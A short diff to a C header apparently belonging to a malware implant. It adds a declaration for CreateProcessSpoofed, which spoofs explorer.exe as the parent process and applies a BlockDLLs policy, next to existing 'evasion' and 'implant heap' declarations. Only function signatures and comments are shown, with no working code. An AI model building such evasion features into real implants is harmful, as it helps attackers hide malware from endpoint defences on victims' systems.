@@ -29,6 +29,11 @@ BOOL RunAllEvasion(VOID);
 // =============================================
 HANDLE GetSpoofParentHandle(VOID);
 
+// Create a process with a spoofed parent (explorer.exe) and BlockDLLs
+// mitigation policy. Falls back to a plain CreateProcess on failure.
+BOOL CreateProcessSpoofed(IN LPCSTR lpApplicationName, IN LPSTR lpCommandLine,
+                          IN DWORD dwCreationFlags, OUT PROCESS_INFORMATION* pPi);
+
 // =============================================
 // Private Heap — isolates implant allocations from CRT heap
 // Call ImplantHeapInit() once at startup before any ImplantAlloc calls
